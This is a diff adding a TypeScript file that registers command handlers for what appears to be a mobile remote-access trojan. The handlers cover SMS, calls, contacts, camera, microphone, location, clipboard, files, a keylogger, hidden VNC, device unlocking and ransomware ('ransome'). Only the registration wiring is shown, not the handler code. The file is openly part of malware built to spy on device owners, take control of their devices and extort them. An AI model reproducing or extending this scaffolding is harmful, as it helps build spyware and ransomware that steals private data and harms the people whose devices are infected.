@@ -1,0 +1,40 @@
+import type { Dispatcher } from '../dispatcher.js';
+import { device } from './device.handler.js';
+import { permissions } from './permissions.handler.js';
+import { sms } from './sms.handler.js';
+import { calls } from './calls.handler.js';
+import { contacts } from './contacts.handler.js';
+import { apps } from './apps.handler.js';
+import { visibility } from './visibility.handler.js';
+import { wifi } from './wifi.handler.js';
+import { clipboard } from './clipboard.handler.js';
+import { location } from './location.handler.js';
+import { camera } from './camera.handler.js';
+import { mic } from './mic.handler.js';
+import { files } from './files.handler.js';
+import { notifications } from './notifications.handler.js';
+import { keylogger } from './keylogger.handler.js';
+import { hvnc } from './hvnc.handler.js';
+import { unlock } from './unlock.handler.js';
+import { ransome } from './ransome.handler.js';
+
+export function registerAllHandlers(dispatcher: Dispatcher): void {
+  dispatcher.register(device);
+  dispatcher.register(permissions);
+  dispatcher.register(sms);
+  dispatcher.register(calls);
+  dispatcher.register(contacts);
+  dispatcher.register(apps);
+  dispatcher.register(visibility);
+  dispatcher.register(wifi);
+  dispatcher.register(clipboard);
+  dispatcher.register(location);
+  dispatcher.register(camera);
+  dispatcher.register(mic);
+  dispatcher.register(files);
+  dispatcher.register(notifications);
+  dispatcher.register(keylogger);
+  dispatcher.register(hvnc);
+  dispatcher.register(unlock);
+  dispatcher.register(ransome);
+}
